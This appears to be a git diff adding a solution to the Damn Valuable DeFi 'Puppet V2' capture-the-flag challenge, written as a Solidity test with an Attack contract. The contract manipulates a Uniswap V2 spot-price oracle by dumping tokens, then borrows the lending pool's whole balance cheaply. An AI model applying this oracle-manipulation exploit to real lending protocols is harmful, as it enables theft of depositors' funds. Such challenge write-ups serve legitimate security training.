@@ -10,6 +10,10 @@ import {WETH} from "solmate/tokens/WETH.sol";
 import {DamnValuableToken} from "../../src/DamnValuableToken.sol";
 import {PuppetV2Pool} from "../../src/puppet-v2/PuppetV2Pool.sol";
 
+interface IUniswapV2Callee {
+    function uniswapV2Call(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external;
+}
+
 contract PuppetV2Challenge is Test {
     address deployer = makeAddr("deployer");
     address player = makeAddr("player");
@@ -98,7 +102,12 @@ contract PuppetV2Challenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_puppetV2() public checkSolvedByPlayer {
-        
+        Attack a =
+            new Attack(player, recovery, weth, token, uniswapV2Factory, uniswapV2Router, uniswapV2Exchange, lendingPool);
+        weth.deposit{value: PLAYER_INITIAL_ETH_BALANCE}();
+        weth.transfer(address(a), PLAYER_INITIAL_ETH_BALANCE);
+        token.transfer(address(a), token.balanceOf(player));
+        a.exploit2();
     }
 
     /**
@@ -107,5 +116,85 @@ contract PuppetV2Challenge is Test {
     function _isSolved() private view {
         assertEq(token.balanceOf(address(lendingPool)), 0, "Lending pool still has tokens");
         assertEq(token.balanceOf(recovery), POOL_INITIAL_TOKEN_BALANCE, "Not enough tokens in recovery account");
+    }
+}
+
+contract Attack is IUniswapV2Callee {
+    address player;
+    address recovery;
+
+    uint256 constant UNISWAP_INITIAL_TOKEN_RESERVE = 100e18;
+    uint256 constant UNISWAP_INITIAL_WETH_RESERVE = 10e18;
+    uint256 constant PLAYER_INITIAL_TOKEN_BALANCE = 10_000e18;
+    uint256 constant PLAYER_INITIAL_ETH_BALANCE = 20e18;
+    uint256 constant POOL_INITIAL_TOKEN_BALANCE = 1_000_000e18;
+
+    WETH weth;
+    DamnValuableToken token;
+    IUniswapV2Factory uniswapV2Factory;
+    IUniswapV2Router02 uniswapV2Router;
+    IUniswapV2Pair uniswapV2Exchange;
+    PuppetV2Pool lendingPool;
+
+    constructor(
+        address _player,
+        address _recovery,
+        WETH _weth,
+        DamnValuableToken _token,
+        IUniswapV2Factory _uniswapV2Factory,
+        IUniswapV2Router02 _uniswapV2Router,
+        IUniswapV2Pair _uniswapV2Exchange,
+        PuppetV2Pool _lendingPool
+    ) {
+        player = _player;
+        recovery = _recovery;
+        weth = _weth;
+        token = _token;
+        uniswapV2Factory = _uniswapV2Factory;
+        uniswapV2Router = _uniswapV2Router;
+        uniswapV2Exchange = _uniswapV2Exchange;
+        lendingPool = _lendingPool;
+    }
+
+    function dump() public {
+        address[] memory path = new address[](2);
+        path[0] = address(token);
+        path[1] = address(weth);
+        uniswapV2Router.swapExactTokensForTokens(
+            token.balanceOf(address(this)), 1, path, address(this), block.timestamp * 2
+        );
+    }
+
+    function approve() public {
+        weth.approve(address(lendingPool), type(uint256).max);
+        token.approve(address(uniswapV2Router), type(uint256).max);
+    }
+
+    function borrow() public {
+        lendingPool.borrow(token.balanceOf(address(lendingPool)));
+    }
+
+    function exploit2() public {
+        approve();
+        dump();
+        borrow();
+        token.transfer(recovery, token.balanceOf(address(this)));
+    }
+
+    function startFlashloan() public {
+        uint256 amount0Out = 0 ether;
+        uint256 amount1Out = UNISWAP_INITIAL_TOKEN_RESERVE - 1;
+        if (uniswapV2Exchange.token0() != address(weth)) {
+            uint256 tmp = amount0Out;
+            amount0Out = amount1Out;
+            amount1Out = tmp;
+        }
+        uniswapV2Exchange.swap(amount0Out, amount1Out, address(this), "aaaa");
+    }
+
+    function uniswapV2Call(address sender, uint256 amount0Out, uint256 amount1Out, bytes calldata data) public {
+        dump();
+        borrow();
+        weth.transfer(address(uniswapV2Exchange), weth.balanceOf(address(this)));
     }
 }
